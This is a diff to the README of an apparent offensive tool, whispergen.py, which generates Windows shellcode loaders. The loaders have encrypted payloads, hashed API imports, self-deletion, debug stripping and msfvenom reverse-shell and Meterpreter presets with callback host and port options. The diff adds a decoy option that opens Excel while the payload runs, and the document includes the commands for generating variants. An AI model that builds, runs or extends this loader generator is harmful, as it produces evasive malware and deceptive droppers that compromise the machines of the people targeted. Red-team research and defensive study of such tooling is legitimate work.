@@ -44,7 +44,7 @@ the copy at content-addressed anchors:
 | `Main.c` payload array | replaced with `nonce \|\| encrypt(payload)`; per-build key split across two byte-literals |
 | `Main.c` decryptor | injected `DecryptPayloadBlob()` (XOR-LCG or RC4) mirroring the Python implementation |
 | `Main.c` wrap sites | wrapped-buffer sizes switch to `PAYLOAD_PLAIN_SIZE`; Writer decrypts before copying |
-| `Common.h` | new CRC-32B hash defines + typed imports for `Sleep`/`CreateFileW`/`GetModuleFileNameW` when the matching flags are used |
+| `Common.h` | new CRC-32B hash defines + typed imports for flag-selected APIs (`Sleep`, `CreateFileW`, `GetModuleFileNameW`, `LoadLibraryA`, `ShellExecuteW`) |
 | `<Name>.sln` / `.vcxproj` | fresh project + solution GUIDs, name, `RootNamespace`, `PlatformToolset`, `legacy_stdio_definitions.lib` |
 | `DbgMacros.h` | `_DBG_FORCE` disabled with `--strip-dbg` (all `DBG()` strings vanish from Release binaries) |
 
@@ -63,7 +63,7 @@ python3 whispergen.py --selftest          # -> selftest: PASS (xor, rc4)
 
 # 2. generate a variant from raw x64 shellcode
 python3 whispergen.py shellcode.bin --name Demo --encrypt rc4 \
-    --sleep 3000 --self-delete --strip-dbg --randomize-hash-tokens \
+    --decoy excel --sleep 3000 --self-delete --strip-dbg --randomize-hash-tokens \
     --no-rwx-reuse --slot teb-tls63
 
 # 3. build on a Windows box (Demo/ copied or cloned there)
@@ -113,10 +113,12 @@ as garbage and crashes the target thread.
 ## CLI reference
 
 ```
-python3 whispergen.py [PAYLOAD | --preset NAME] [--encrypt {plain,xor,rc4}]
+python3 whispergen.py [PAYLOAD | --preset {calc,cmd,messagebox,
+                                           meterpreter_reverse_tcp,shell_reverse_tcp}]
+                     [--encrypt {plain,xor,rc4}]
                      [--name NAME] [--out DIR] [--sleep MS] [--self-delete]
-                     [--strip-dbg] [--randomize-hash-tokens] [--no-rwx-reuse]
-                     [--no-hardened-children]
+                     [--decoy PROGRAM] [--strip-dbg] [--randomize-hash-tokens]
+                     [--no-rwx-reuse] [--no-hardened-children]
                      [--slot {peb-spare,peb-ppir,teb-tls63}]
                      [--toolset VER] [--lhost IP] [--lport PORT]
                      [--build] [--selftest]
@@ -131,6 +133,7 @@ python3 whispergen.py [PAYLOAD | --preset NAME] [--encrypt {plain,xor,rc4}]
 | `--selftest` | test | full-generation verification suite, ignores PAYLOAD |
 | `--preset NAME` | behavior | render payload via msfvenom: `calc`, `cmd`, `messagebox`, `shell_reverse_tcp`, `meterpreter_reverse_tcp` (replaces PAYLOAD file) |
 | `--lhost IP` / `--lport PORT` | behavior | callback address/port for reverse presets (default port 4444) |
+| `--decoy PROGRAM` | behavior | visibly open a decoy (e.g. `excel`) as a normal, separate process on run — App Paths resolution like the Run dialog; a missing decoy is logged, never fatal |
 
 Every build also gets fresh project/solution GUIDs and a `build-manifest.json`
 recording tool version, timestamp, template commit, cipher, key/nonce hex,
